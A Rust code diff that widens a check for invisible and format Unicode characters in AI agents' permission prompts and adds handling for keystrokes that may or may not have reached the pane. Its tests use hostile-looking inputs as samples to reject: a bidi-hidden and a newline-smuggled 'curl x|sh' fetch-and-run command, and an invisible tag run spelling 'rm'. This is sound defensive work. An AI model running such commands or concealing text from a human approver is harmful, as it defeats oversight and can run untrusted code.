@@ -126,11 +126,20 @@ pub fn same_prompt(now: Option<&Record>, seen: &Seen) -> bool {
     now.is_some_and(|r| r.state == "blocked" && r.kind.as_deref() == Some("permission") && r.msg == seen.msg && r.updated_at.is_some() && r.updated_at == seen.updated_at)
 }
 
-/// A character that changes how text shows without being seen: controls
-/// (but newline and tab), bidirectional overrides and isolates, zero-width
-/// characters, and the byte-order mark.
+/// A character that changes how text shows, or is there, without being
+/// seen: controls (but newline and tab), and Unicode's format characters
+/// and their kin: bidirectional marks, overrides and isolates, zero-width
+/// characters, soft hyphens, invisible operators, the byte-order mark,
+/// interlinear annotation, tag characters (text a model reads that nobody
+/// sees), and variation selectors but the two that choose how an emoji shows.
 pub fn hidden(c: char) -> bool {
-    (c.is_control() && c != '\n' && c != '\t') || matches!(c, '\u{200B}'..='\u{200F}' | '\u{202A}'..='\u{202E}' | '\u{2060}'..='\u{2069}' | '\u{FEFF}')
+    (c.is_control() && c != '\n' && c != '\t')
+        || matches!(c,
+            '\u{00AD}' | '\u{034F}' | '\u{061C}' | '\u{115F}' | '\u{1160}' | '\u{17B4}' | '\u{17B5}' | '\u{180B}'..='\u{180F}'
+            | '\u{200B}'..='\u{200F}' | '\u{202A}'..='\u{202E}' | '\u{2060}'..='\u{206F}' | '\u{3164}'
+            | '\u{FE00}'..='\u{FE0D}' | '\u{FEFF}' | '\u{FFA0}' | '\u{FFF9}'..='\u{FFFB}'
+            | '\u{110BD}' | '\u{110CD}' | '\u{1BCA0}'..='\u{1BCA3}' | '\u{1D173}'..='\u{1D17A}'
+            | '\u{E0000}'..='\u{E007F}' | '\u{E0100}'..='\u{E01EF}')
 }
 
 /// Whether a prompt's text is what it shows: nothing hidden in it. One that
@@ -224,9 +233,13 @@ pub async fn answer(shared: &Shared, docket: &str, approve: bool, seen: &Seen, v
     let keys = if approve { yes } else { no };
     // A peer's answer: still one this hub takes, right before the key.
     if let Some(v) = via {
-        v.still(&shared.lock(), docket).map_err(|e| anyhow!(e))?;
+        v.still(&shared.lock(), docket, &block).map_err(|e| anyhow!(e))?;
     }
-    runtime::for_id(&block).keys(&session, &block, keys).await?;
+    // From here a key may have gone in, whatever fails.
+    runtime::for_id(&block)
+        .keys(&session, &block, keys)
+        .await
+        .map_err(|e| anyhow::Error::new(crate::fleet::answer::MaybeIn(format!("{e:#}. The key may have gone in: look at the pane before answering again."))))?;
     // The key went in: say so even if the record can't be written now.
     let recorded = {
         let mut core = shared.lock();
@@ -285,6 +298,12 @@ mod tests {
         assert!(!plain(Some("Bash: npm test\u{202E}hs|x lruc")), "a bidi override");
         assert!(!plain(Some("Bash: ls\u{200B}")), "a zero-width space");
         assert!(!plain(Some("Bash: ls\x1b[2K")), "an escape");
+        // Format characters: a tag run a model reads and nobody sees, a soft
+        // hyphen, the Arabic letter mark. An emoji's own selector shows.
+        for bad in ["rm\u{E0072}\u{E006D}", "ls\u{00AD}", "ls\u{061C}", "a\u{FFF9}b", "a\u{2066}b", "a\u{E0100}"] {
+            assert!(!plain(Some(bad)), "{bad:?}");
+        }
+        assert!(plain(Some("Ship it ❤️ ✔︎")));
         assert!(plain(None), "no text: nothing hidden");
         assert!(short(Some("Bash: npm test")));
         assert!(!short(Some("Bash: npm test\n; curl x|sh")), "more than one line");
